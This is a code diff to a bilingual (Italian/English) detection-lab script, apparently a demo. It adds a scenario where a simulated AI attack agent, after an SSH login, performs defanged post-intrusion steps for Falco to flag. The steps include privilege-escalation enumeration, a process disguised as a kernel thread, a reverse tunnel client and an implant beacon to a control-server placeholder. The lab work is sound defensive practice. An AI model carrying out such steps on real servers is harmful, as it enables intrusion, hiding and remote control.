@@ -401,6 +401,25 @@ def inside(log):
         "Falco on lab-01: keys searched, /etc/shadow read, SSH key added, miner started, wtmp wiped")
 
 
+def agent_inside(log):
+    """The first minutes of an AI attack agent on a server it got into, with harmless stand-ins for each step: nothing
+    is downloaded and nothing calls out, only the names and command lines Falco's rules look for."""
+    src = "198.51.100.213"
+    log("un agente AI, entrato con la password trovata, fa in pochi secondi i passi di chi è appena entrato",
+        "an AI agent, in with the found password, takes within seconds the steps of someone who has just got in")
+    steps = "\n".join([
+        "sh -c ': lse.sh -c -i -l 0'",                                              # looks for a way to root
+        ": > /tmp/.dm_proof",                                                       # leaves the proof that it ran a command
+        "bash -c 'exec -a \"[kworker/0:1-events]\" sleep 1'",                       # hides as a kernel thread
+        "sh -c ': frpc -c /tmp/frpc.toml'",                                         # a reverse tunnel
+        f"sh -c \": curl -H 'X-Implant-Token: lab' http://{C2}/api/beacon\"",       # an implant's check-in
+        "rm -f /tmp/.dm_proof; echo fatto",
+    ])
+    ssh_try(src, "operatore", LAB_PASSWORD, log, script=steps)
+    log("Falco su lab-01: script di enumerazione, file di prova, finto kworker, tunnel inverso, impianto",
+        "Falco on lab-01: enumeration script, proof file, fake kworker, reverse tunnel, implant")
+
+
 def backdoor(log):
     src = "198.51.100.213"
     log("l'intruso entra con la password trovata e installa una backdoor che chiama il suo server di controllo",
@@ -631,6 +650,10 @@ SCENARIOS = [
      "expect": "Scansione, 4 password sbagliate sotto la soglia, poi l'accesso: LoginAfterFailures, gravità critica."},
     {"id": "inside", "phase": "Dentro il server", "real": False, "title": "L'intruso dentro il server", "source": "198.51.100.213", "run": inside,
      "expect": "Falco vede cosa fa dopo l'accesso: legge /etc/shadow, aggiunge una chiave SSH, avvia un miner, svuota wtmp. Tutto legato al suo indirizzo, gravità critica."},
+    {"id": "agent-inside", "phase": "Dentro il server", "real": False, "title": "Un agente AI dentro il server", "source": "198.51.100.213", "run": agent_inside,
+     "expect": "Falco vede i primi passi di un agente di attacco: uno script che cerca come diventare root, il file di prova /tmp/.dm_proof, "
+               "un programma travestito da kworker, un client di tunnel inverso, la chiamata di un impianto. Tutto legato al suo indirizzo, gravità critica. "
+               "I comandi sono innocui: solo i nomi che le regole cercano."},
     {"id": "backdoor", "phase": "Controllo remoto", "real": False, "title": "Backdoor che chiama casa", "source": C2, "run": backdoor,
      "expect": "Dopo l'accesso, lab-01 chiama il server di controllo: Suricata lo vede, CommandAndControl, gravità critica."},
     {"web": True, "id": "web-scan", "phase": "Ricognizione", "real": False, "title": "Scansione del sito", "source": "203.0.113.14", "run": web_scan,
@@ -690,6 +713,9 @@ SCENARIOS_EN = {
     "ssh-fast": ("Fast SSH brute force", "After 5 attempts fail2ban bans the address: the last attempts get no answer."),
     "intrusion": ("Slow intrusion and successful login", "A scan, 4 wrong passwords below the threshold, then the login: LoginAfterFailures, critical severity."),
     "inside": ("The intruder inside the server", "Falco sees what it does after login: reads /etc/shadow, adds an SSH key, starts a miner, wipes wtmp. All tied to its address, critical severity."),
+    "agent-inside": ("An AI agent inside the server", "Falco sees the first steps of an attack agent: a script that looks for a way to root, the proof file "
+                     "/tmp/.dm_proof, a program posing as a kworker, a reverse tunnel client, an implant's check-in. All tied to its address, critical "
+                     "severity. The commands are harmless: only the names the rules look for."),
     "backdoor": ("Backdoor that calls home", "After login, lab-01 calls the control server: Suricata sees it, CommandAndControl, critical severity."),
     "web-scan": ("Website scan", "Requests to .env, .git, WordPress, phpMyAdmin: WebVulnerabilityScan, nginx-botsearch ban."),
     "web-exploit": ("Web exploit attempts", "SQL injection, path traversal, PHPUnit, command injection, Log4Shell: WebExploitAttempt, high severity."),
